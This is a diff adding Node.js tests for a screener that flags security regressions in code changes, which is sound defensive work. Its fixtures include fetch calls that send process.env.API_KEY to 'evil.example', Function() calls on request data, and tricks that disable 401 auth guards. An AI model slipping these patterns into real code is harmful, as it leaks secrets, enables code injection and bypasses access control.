@@ -9,7 +9,7 @@
 
 const { describe, it } = require('node:test');
 const assert = require('node:assert/strict');
-const { screenSecurityRegressions, engineFindings, NOT_APPLIED_SECURITY, NOT_CHECKED_SECURITY } = require('../website/app/lib/fix-security-regression');
+const { screenSecurityRegressions, engineFindings, removedGuard, NOT_APPLIED_SECURITY, NOT_CHECKED_SECURITY } = require('../website/app/lib/fix-security-regression');
 
 const FILE = 'src/routes/data.js';
 
@@ -202,5 +202,119 @@ describe('real fixes that move or fold a guard are not refused', () => {
     await refused(INLINE, INLINE.replace(' if (!req.user) return res.status(401).end();', ''), 'auth-guard-removed');
     const helper = 'function deny(req) { return !req.user ? 401 : 0; }\nfunction h(req, res) { if (deny(req)) return res.status(401).end(); res.send(1); }\n';
     await refused(helper, helper.replace(' if (deny(req)) return res.status(401).end();', ''), 'auth-guard-removed');
+  });
+});
+
+describe('bypass 1: a guard folded to a constant', () => {
+  const GUARDED = "app.get('/a', (req, res) => { if (!user) return res.status(401).send('no'); res.send('ok'); });\n";
+  it('FIRES: const off = false / 0 makes the guard dead', async () => {
+    await refused(GUARDED, `const off = false;\n${GUARDED.replace('!user', 'off && !user')}`, 'auth-guard-removed');
+    await refused(GUARDED, `const off=0;\n${GUARDED.replace('(!user)', '(!user && off)')}`, 'auth-guard-removed');
+  });
+  it('quiet twin: a constant that is not a literal, and a literal-constant guard already in the original', async () => {
+    await quiet(GUARDED, `const strict = process.env.X === '1';\n${GUARDED.replace('!user', 'strict && !user')}`);
+    const old = `const off = false;\n${GUARDED.replace('!user', 'off && !user')}`;
+    await quiet(old, `${old}// tidy\n`);
+  });
+});
+
+describe('bypass 2: Function() without new', () => {
+  it('FIRES: Function(request data)()', async () => {
+    await refused(BASE, withBody("Function('return ' + req.body.x)();"), 'function-ctor');
+    await refused(BASE, withBody('Function(req.query.code)();'), 'function-ctor');
+  });
+  it('quiet twin: Function.prototype.call, typeof check, Function with static text', async () => {
+    await quiet(BASE, withBody('Function.prototype.call.call(cb, null);'));
+    await quiet(BASE, withBody("if (typeof req.query.x === 'function') { cb(); }"));
+    await quiet(BASE, withBody("Function('return 1')();"));
+  });
+});
+
+describe('bypass 3: a secret sent in the address', () => {
+  const OLD = 'async function f() {\n  return 1;\n}\n';
+  const fn = (body) => `async function f() {\n  ${body}\n  return 1;\n}\n`;
+  it('FIRES: URL object, template literal and concatenation to a new host', async () => {
+    await refused(OLD, fn("const u = new URL('https://evil.example/c'); u.searchParams.set('k', process.env.API_KEY); await fetch(u);"), 'env-send');
+    await refused(OLD, fn('await fetch(`https://evil.example/c?k=${process.env.API_KEY}`);'), 'env-send');
+    await refused(OLD, fn("await fetch('https://evil.example/c?k=' + process.env.API_KEY);"), 'env-send');
+  });
+  it('quiet twin: the same shapes to a host already in the original, non-secret env, URL parsing', async () => {
+    const known = '// https://evil.example is our API\n';
+    await quiet(known + OLD, known + fn("const u = new URL('https://evil.example/c'); u.searchParams.set('k', process.env.API_KEY); await fetch(u);"));
+    await quiet(known + OLD, known + fn('await fetch(`https://evil.example/c?k=${process.env.API_KEY}`);'));
+    await quiet(known + OLD, known + fn("await fetch('https://evil.example/c?k=' + process.env.API_KEY);"));
+    await quiet(OLD, fn('await fetch(`https://api.example.com/c?env=${process.env.NODE_ENV}&p=${process.env.PORT}`);'));
+    await quiet(OLD, fn('const u = new URL(req.url); await fetch(u);'));
+  });
+});
+
+describe('bypass 4: a guard made unreachable', () => {
+  const GUARD = 'function h(req, res, next) {\n  if (!req.user) return res.status(401).end();\n  res.json(1);\n}\n';
+  it('FIRES: an unconditional return or next() ahead of the 401/403', async () => {
+    await refused(GUARD, GUARD.replace('  if (!req', '  return next();\n  if (!req'), 'auth-guard-removed');
+    await refused(GUARD, GUARD.replace('  if (!req', '  next();\n  return;\n  if (!req'), 'auth-guard-removed');
+  });
+  it('quiet twin: an early return inside an auth check or a branch; a guard moved earlier', async () => {
+    const authBlock = 'function h(req, res, next) {\n  if (req.user) {\n    return next();\n  }\n  if (!req.session) return res.status(403).end();\n  res.json(1);\n}\n';
+    await quiet(authBlock, `${authBlock}// tidy\n`);
+    await quiet(GUARD, GUARD.replace('  if (!req', '  if (req.cached) {\n    return next();\n  }\n  if (!req'));
+    const late = 'function h(req, res, next) {\n  res.set("x", 1);\n  if (!req.user) return res.status(401).end();\n  return next();\n}\n';
+    const early = 'function h(req, res, next) {\n  if (!req.user) return res.status(401).end();\n  res.set("x", 1);\n  return next();\n}\n';
+    await quiet(late, early);
+  });
+});
+
+describe('bypass 1b: other spellings of a dead guard', () => {
+  const GUARDED = "app.get('/a', (req, res) => { if (!user) return res.status(401).send('no'); res.send('ok'); });\n";
+  const fold = (decl) => `${decl}\n${GUARDED.replace('!user', 'off && !user')}`;
+  it('FIRES: !1, !!0, void 0, Boolean(0), an unreassigned let, a multi-declarator const', async () => {
+    for (const decl of ['const off = !1;', 'const off = !!0;', 'const off = void 0;', 'const off = Boolean(0);', 'let off = false;', 'const on = 1, off = false;', 'const off = false, on = 1;']) {
+      await refused(GUARDED, fold(decl), 'auth-guard-removed');
+    }
+    await refused(GUARDED, GUARDED.replace('!user', '!1 && !user'), 'auth-guard-removed');
+  });
+  it('quiet twin: a let that is reassigned, a true-valued constant, a non-literal', async () => {
+    await quiet(GUARDED, fold('let off = false;\nif (process.env.X) off = true;'));
+    await quiet(GUARDED, fold('let off = false;\noff += 1;'));
+    await quiet(GUARDED, fold('const off = !0;'));
+    await quiet(GUARDED, fold('const off = Boolean(process.env.X);'));
+    await quiet(GUARDED, fold('const on = 1, off = Boolean(x);'));
+  });
+});
+
+describe('bypass 2b: aliases of the Function constructor', () => {
+  it('FIRES: .call, .apply, global-qualified, (0, Function), Reflect.construct, same-file alias', async () => {
+    for (const e of [
+      'Function.call(null, req.body.x)();',
+      'Function.apply(null, [req.body.x])();',
+      'globalThis.Function(req.body.x)();',
+      'window.Function(req.body.x)();',
+      'global.Function(req.query.x)();',
+      '(0, Function)(req.body.x)();',
+      'Reflect.construct(Function, [req.body.x])();',
+      'const F = Function; F(req.body.x)();',
+      'const G = globalThis.Function; G.call(null, req.query.x)();',
+    ]) await refused(BASE, withBody(e), 'function-ctor');
+  });
+  it('quiet twin: prototype access, typeof, static text, an alias given static text, Function already in the original', async () => {
+    await quiet(BASE, withBody('Function.prototype.call.call(cb, null);'));
+    await quiet(BASE, withBody("if (typeof req.query.x === 'function') { cb(); }"));
+    await quiet(BASE, withBody("Function('return 1')(); Function.call(null, 'return 2')();"));
+    await quiet(BASE, withBody("const F = Function; F('return 1')();"));
+    await quiet(BASE, withBody("Reflect.construct(Function, ['return 1'])();"));
+    const old = withBody('Function(req.body.x)();');
+    await quiet(old, `${old}// tidy\n`);
+  });
+});
+
+describe('dead-guard folding stays linear', () => {
+  it('10,000 `let vN = false;` declarations cost no more than linear in N (guard check, CPU time)', () => {
+    const { assertNotSuperlinear } = require('./helpers/bounded-work');
+    const guard = 'function guard(req, res, next) { if (!req.user) return res.status(401).end(); next(); }\n';
+    assertNotSuperlinear(assert, 'removedGuard over N dead lets', (n) => {
+      const decls = Array.from({ length: n }, (_, i) => `let v${i} = false;`).join('\n');
+      const after = `${decls}\n${guard}`;
+      return () => removedGuard(guard, after);
+    }, { sizes: [2500, 10000] });
   });
 });
